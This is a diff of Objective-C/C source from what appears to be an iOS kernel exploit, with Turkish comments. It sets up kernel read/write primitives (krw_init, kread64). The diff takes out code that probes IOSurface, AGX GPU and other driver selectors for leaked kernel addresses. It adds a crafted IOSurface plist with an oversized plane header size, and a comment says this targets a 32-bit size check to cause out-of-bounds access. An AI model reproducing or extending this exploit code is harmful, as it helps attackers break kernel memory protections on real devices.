@@ -85,24 +85,6 @@ static uint64_t extract_kva_candidate(uint64_t val) {
     return 0;
 }
 
-static void scan_buffer_for_kva(const uint8_t *buf,
-                                 size_t len,
-                                 const char *tag,
-                                 uint64_t *outKva) {
-    if (!buf || len < sizeof(uint64_t) || !outKva) return;
-    for (size_t off = 0; off + sizeof(uint64_t) <= len; off += sizeof(uint64_t)) {
-        uint64_t v = 0;
-        memcpy(&v, buf + off, sizeof(v));
-        uint64_t cand = extract_kva_candidate(v);
-        if (cand != 0) {
-            observer_log(@"[Leak/%s] off=0x%zx val=0x%llx kva=0x%llx", tag, off, v, cand);
-            if (*outKva == 0) {
-                *outKva = cand;
-            }
-        }
-    }
-}
-
 static NSString *normal_xml(void) {
     return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -115,6 +97,7 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
+/* F1OOB 32-bit boyut kontrolunu hedefleyen tekil yuzey tanimi */
 static NSString *build_base_xml(void) {
     return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -124,6 +107,7 @@ static NSString *build_base_xml(void) {
            "<key>IOSurfaceHeight</key><integer>64</integer>"
            "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
            "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+           "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
            "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
            "<key>IOSurfaceSliceCount</key><integer>4</integer>"
            "<key>IOSurfacePlaneInfo</key><array><dict>"
@@ -131,7 +115,9 @@ static NSString *build_base_xml(void) {
            "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
            "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
            "<key>IOSurfacePlaneBytesPerRow</key><integer>256</integer>"
-           "<key>IOSurfacePlaneSize</key><integer>16384</integer>"
+           "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
+           "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>16384</integer>"
+           "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>1073741824</integer>"
            "</dict></array></dict></plist>\n";
 }
 
@@ -282,138 +268,6 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
-/* 1. Oncelikli hat: IOSurfaceRoot + AGX sızıntı odaklı tarama */
-static void scan_primary_surface_and_agx_leaks(io_connect_t surfConn,
-                                               uint32_t sid,
-                                               uint64_t *outKva) {
-    /* IOSurfaceRoot seçicileri: skaler ve yapı dönüşlerinde KVA veya KERN_SUCCESS yakala */
-    for (uint32_t sel = 1; sel <= 32; sel++) {
-        uint64_t inSc[2] = { (uint64_t)sid, 0 };
-        uint64_t outSc[4] = { 0 };
-        uint32_t outScCnt = 4;
-        uint8_t inSt[0x40] = { 0 };
-        uint8_t outSt[0x200] = { 0 };
-        size_t outStSz = sizeof(outSt);
-
-        *(uint32_t *)(inSt + 0x00) = sid;
-        kern_return_t kr = IOConnectCallMethod(surfConn, sel, inSc, 2, inSt, sizeof(inSt),
-                                               outSc, &outScCnt, outSt, &outStSz);
-        if (kr == KERN_SUCCESS) {
-            observer_log(@"[Pri/SurfOK] sel=%u scCnt=%u stSz=%zu", sel, outScCnt, outStSz);
-            for (uint32_t k = 0; k < outScCnt; k++) {
-                uint64_t c = extract_kva_candidate(outSc[k]);
-                if (c != 0) {
-                    observer_log(@"[Leak/SurfSc] sel=%u idx=%u val=0x%llx kva=0x%llx",
-                                 sel, k, outSc[k], c);
-                    if (*outKva == 0) *outKva = c;
-                }
-            }
-            scan_buffer_for_kva(outSt, outStSz, "SurfSt", outKva);
-        } else if (kr != kIOReturnUnsupported &&
-                   kr != kIOReturnBadArgument &&
-                   kr != kIOReturnNotPermitted) {
-            observer_log(@"[Pri/SurfHit] sel=%u kr=0x%x", sel, kr);
-        }
-    }
-
-    /* AGX istemci tipleri (0..3) ve seçicileri (0..20) */
-    const char *svcName = "none";
-    for (uint32_t openType = 0; openType <= 3; openType++) {
-        io_service_t agx = find_agx_service(&svcName);
-        if (!agx) break;
-
-        io_connect_t ac = 0;
-        kern_return_t openKr = IOServiceOpen(agx, mach_task_self(), openType, &ac);
-        IOObjectRelease(agx);
-        if (openKr != KERN_SUCCESS || ac == 0) continue;
-
-        for (uint32_t sel = 0; sel <= 20; sel++) {
-            uint8_t in[0x100] = { 0 };
-            uint8_t out[0x400] = { 0 };
-            *(uint32_t *)(in + 0x00) = 0x82;
-            *(uint32_t *)(in + 0x38) = sid;
-
-            uint64_t inSc[2] = { (uint64_t)sid, 0 };
-            uint64_t outSc[4] = { 0 };
-            uint32_t outScCnt = 4;
-            size_t outSz = sizeof(out);
-
-            kern_return_t kr = IOConnectCallMethod(ac, sel, inSc, 2, in, sizeof(in),
-                                                   outSc, &outScCnt, out, &outSz);
-            if (kr == KERN_SUCCESS) {
-                observer_log(@"[Pri/AgxOK] svc=%s t=%u sel=%u scCnt=%u outSz=%zu",
-                             svcName, openType, sel, outScCnt, outSz);
-                for (uint32_t k = 0; k < outScCnt; k++) {
-                    uint64_t c = extract_kva_candidate(outSc[k]);
-                    if (c != 0) {
-                        observer_log(@"[Leak/AgxSc] sel=%u idx=%u val=0x%llx kva=0x%llx",
-                                     sel, k, outSc[k], c);
-                        if (*outKva == 0) *outKva = c;
-                    }
-                }
-                scan_buffer_for_kva(out, outSz, "AgxOut", outKva);
-            } else if (kr != kIOReturnUnsupported &&
-                       kr != kIOReturnBadArgument &&
-                       kr != kIOReturnNotPermitted) {
-                observer_log(@"[Pri/AgxHit] svc=%s t=%u sel=%u kr=0x%x",
-                             svcName, openType, sel, kr);
-            }
-        }
-        IOServiceClose(ac);
-    }
-}
-
-/* 2. Ikincil hat: Önce erişim/özellik veren diğer sürücülerde sızıntı taraması */
-static void scan_secondary_drivers_leaks(uint32_t sid, uint64_t *outKva) {
-    const char *secClasses[] = {
-        "AppleJPEGDriver",
-        "IOMobileFramebuffer",
-        "IOMobileFramebufferAP",
-        "AppleAVE2Driver",
-        "IOSurfaceAccelerator"
-    };
-
-    for (size_t i = 0; i < sizeof(secClasses) / sizeof(secClasses[0]); i++) {
-        io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(secClasses[i]));
-        if (!s) continue;
-
-        io_connect_t c = 0;
-        kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &c);
-        if (okr == KERN_SUCCESS && c != 0) {
-            for (uint32_t sel = 0; sel <= 10; sel++) {
-                uint64_t inSc[1] = { (uint64_t)sid };
-                uint64_t outSc[4] = { 0 };
-                uint32_t outScCnt = 4;
-                uint8_t outSt[0x200] = { 0 };
-                size_t outStSz = sizeof(outSt);
-
-                kern_return_t kr = IOConnectCallMethod(c, sel, inSc, 1, &sid, sizeof(sid),
-                                                       outSc, &outScCnt, outSt, &outStSz);
-                if (kr == KERN_SUCCESS) {
-                    observer_log(@"[Sec/OK] cls=%s sel=%u scCnt=%u stSz=%zu",
-                                 secClasses[i], sel, outScCnt, outStSz);
-                    for (uint32_t k = 0; k < outScCnt; k++) {
-                        uint64_t cva = extract_kva_candidate(outSc[k]);
-                        if (cva != 0) {
-                            observer_log(@"[Leak/SecSc] cls=%s sel=%u val=0x%llx kva=0x%llx",
-                                         secClasses[i], sel, outSc[k], cva);
-                            if (*outKva == 0) *outKva = cva;
-                        }
-                    }
-                    scan_buffer_for_kva(outSt, outStSz, secClasses[i], outKva);
-                } else if (kr != kIOReturnUnsupported &&
-                           kr != kIOReturnBadArgument &&
-                           kr != kIOReturnNotPermitted) {
-                    observer_log(@"[Sec/Hit] cls=%s sel=%u kr=0x%x",
-                                 secClasses[i], sel, kr);
-                }
-            }
-            IOServiceClose(c);
-        }
-        IOObjectRelease(s);
-    }
-}
-
 int krw_init(void) {
     if (gKernelBase != 0 && verify_kernel_va_range(gKernelBase)) return KRW_SUCCESS;
 
@@ -461,8 +315,8 @@ int krw_init(void) {
     }
 
     uint32_t sid = create_surface(gConn, build_base_xml(), &surfKr);
+    observer_log(@"F1OOB test yüzey sid=%u surfKr=0x%x", sid, surfKr);
     if (!sid) {
-        observer_log(@"Yüzey oluşturulamadı: kr=0x%x", surfKr);
         return KRW_ERR_SURFACE_CREATE;
     }
 
@@ -483,12 +337,10 @@ int krw_init(void) {
     uint64_t span = 0;
     kern_return_t mapKr = KERN_FAILURE;
     uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKr);
-    observer_log(@"Odak tarama yüzeyi sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
+    observer_log(@"F1OOB AGX eşleme sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
                  sid, alloc, ga, span, mapKr);
 
-    uint64_t foundKva = 0;
-    scan_primary_surface_and_agx_leaks(gConn, sid, &foundKva);
-    scan_secondary_drivers_leaks(sid, &foundKva);
+    uint64_t foundKva = extract_kva_candidate(ga);
 
     if (gSurf) CFRelease(gSurf);
     if (gAgxConn) IOServiceClose(gAgxConn);
@@ -498,7 +350,6 @@ int krw_init(void) {
     gAgxConn = ac;
     gRawGpuVa = ga;
     gAgxSpan = span;
-    gAgxVa = ga;
 
     if (verify_kernel_va_range(foundKva)) {
         gKernelBase = foundKva;
@@ -518,7 +369,7 @@ uint64_t kread64(uint64_t kaddr) {
         return val;
     }
 
-    if (!gF1Buf || !gRd64Pso || !gQueue) return 0;
+    if (!gF1Buf || !gRd64Pso || !gQueue || gAgxVa == 0) return 0;
     if (!pp_validate_kernel_address(kaddr)) return 0;
     if (!pp_acquire_execution_lock()) return 0;
 
